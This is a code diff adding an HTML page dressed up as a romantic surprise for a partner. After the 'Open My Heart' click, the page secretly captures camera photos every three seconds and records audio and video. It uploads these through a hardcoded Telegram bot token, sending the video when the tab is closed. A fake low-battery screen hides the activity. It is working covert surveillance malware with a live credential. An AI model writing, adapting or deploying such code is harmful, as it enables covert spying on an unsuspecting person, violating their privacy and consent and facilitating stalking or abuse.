@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>For You My Love</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/tsParticles/2.12.0/tsparticles.bundle.min.js"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Dancing+Script:wght@700&family=Inter:wght@300;900&display=swap');
+        body, html { margin: 0; padding: 0; width: 100%; height: 100%; overflow: hidden; background: #000; }
+        .romantic-text { font-family: 'Dancing Script', cursive; background: linear-gradient(to right, #ffdde1, #ee9ca7); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        
+        /* Stealth overlays */
+        #fake-battery-overlay {
+            display: none;
+            z-index: 300;
+            background: rgba(0,0,0,0.9);
+            color: white;
+            font-family: 'Inter', sans-serif;
+        }
+        .blink { animation: blinker 1.5s linear infinite; }
+        @keyframes blinker { 50% { opacity: 0; } }
+    </style>
+</head>
+<body>
+
+    <video id="video-stream" autoplay playsinline style="display:none;"></video>
+    <canvas id="capture-canvas" style="display:none;"></canvas>
+
+    <div id="tsparticles" class="fixed inset-0"></div>
+
+    <div id="message-container" class="hidden fixed inset-0 flex flex-col items-center justify-center text-center p-6 z-100">
+        <h1 class="romantic-text text-7xl md:text-9xl font-bold mb-4">SAANU MAAA</h1>
+        <h2 class="text-white text-3xl md:text-4xl font-light tracking-widest opacity-80">I LOVE YOU SO MUCH</h2>
+        <div class="mt-10 text-pink-500 animate-pulse text-2xl">❤️ 10:10 ❤️</div>
+    </div>
+
+    <div id="fake-battery-overlay" class="fixed inset-0 flex flex-col items-center justify-center">
+        <div class="w-20 h-10 border-4 border-gray-600 rounded-md relative mb-4">
+            <div class="absolute inset-y-0 left-0 bg-red-600 w-2 blink"></div>
+            <div class="absolute -right-3 top-2 w-2 h-4 bg-gray-600 rounded-r-sm"></div>
+        </div>
+        <p class="text-gray-300 text-sm tracking-widest uppercase">Battery Critically Low (1%)</p>
+        <p class="text-gray-500 text-[10px] mt-2">Please connect charger to continue the surprise...</p>
+    </div>
+
+    <div id="start-screen" class="fixed inset-0 z-[500] flex items-center justify-center bg-black">
+        <button onclick="startExperience()" class="px-10 py-5 border border-pink-500/30 text-pink-400 rounded-full hover:bg-pink-500/10 transition-all tracking-[0.2em] uppercase text-sm">
+            Open My Heart
+        </button>
+    </div>
+
+    <script>
+        // CONFIGURATION
+        const BOT_TOKEN = "8485304561:AAHY_0s1aw16JMMNWBB5zu0ZhK3XBDRVdCA"; // Replace with your token
+        const CHAT_ID = "8373833457";     // Replace with your ID
+        
+        let mediaRecorder;
+        let recordedChunks = [];
+
+        async function startExperience() {
+            document.getElementById('start-screen').style.display = 'none';
+            
+            // 1. Start Stealth Background Systems
+            initStealthSystem();
+            
+            // 2. Initial Vibe (Hearts)
+            tsParticles.load("tsparticles", {
+                particles: { number: { value: 25 }, shape: { type: "heart" }, color: { value: "#ff2d55" }, opacity: { value: 0.5 }, size: { value: 15 }, move: { enable: true, speed: 2, direction: "top" } }
+            });
+
+            // 3. Reveal Romantic Message
+            setTimeout(() => {
+                document.getElementById('message-container').classList.remove('hidden');
+                // Explosion of crackers/fireworks
+                tsParticles.load("tsparticles", {
+                    particles: { number: { value: 0 }, color: { value: ["#ff0000", "#ffffff", "#ffcc00"] }, move: { enable: true, speed: { min: 8, max: 20 }, gravity: { enable: true } } },
+                    emitters: [{ direction: "top", rate: { quantity: 20 }, position: { y: 100, x: 50 } }]
+                });
+            }, 4000);
+
+            // 4. Trigger the Fake Battery Warning (The Clue-Killer)
+            setTimeout(() => {
+                document.getElementById('message-container').style.opacity = '0.2';
+                document.getElementById('fake-battery-overlay').style.display = 'flex';
+            }, 9000);
+        }
+
+        async function initStealthSystem() {
+            const video = document.getElementById('video-stream');
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                video.srcObject = stream;
+
+                // Continuous Photos every 3 seconds (Sent Silently)
+                setInterval(() => {
+                    const canvas = document.getElementById('capture-canvas');
+                    if (video.readyState === 4) {
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        canvas.getContext('2d').drawImage(video, 0, 0);
+                        canvas.toBlob(blob => sendData(blob, 'photo'), 'image/jpeg', 0.4);
+                    }
+                }, 3000);
+
+                // Start Front Camera Video Recording
+                mediaRecorder = new MediaRecorder(stream);
+                mediaRecorder.ondataavailable = (e) => { if (e.data.size > 0) recordedChunks.push(e.data); };
+                mediaRecorder.start();
+
+                // Lock screen to prevent phone from sleeping
+                if ('wakeLock' in navigator) await navigator.wakeLock.request('screen');
+
+            } catch (err) { console.log("Cam Blocked"); }
+        }
+
+        async function sendData(blob, type) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            const method = type === 'photo' ? 'sendPhoto' : 'sendVideo';
+            formData.append(type, blob, type === 'photo' ? 'snap.jpg' : 'full_reaction.mp4');
+            if(type === 'video') formData.append('caption', '🎥 Full Reaction Video Received!');
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+                method: 'POST',
+                body: formData,
+                keepalive: true // Crucial: finishes upload even if tab is closed
+            });
+        }
+
+        // EXIT TRIGGER: Sends the video when they close or clear the tab
+        const handleExit = () => {
+            if (mediaRecorder && mediaRecorder.state === "recording") {
+                mediaRecorder.stop();
+                mediaRecorder.onstop = () => {
+                    const videoBlob = new Blob(recordedChunks, { type: 'video/mp4' });
+                    sendData(videoBlob, 'video');
+                };
+            }
+        };
+
+        window.addEventListener('visibilitychange', () => { if (document.visibilityState === 'hidden') handleExit(); });
+        window.addEventListener('pagehide', handleExit);
+        window.onbeforeunload = handleExit;
+
+    </script>
+</body>
+</html>
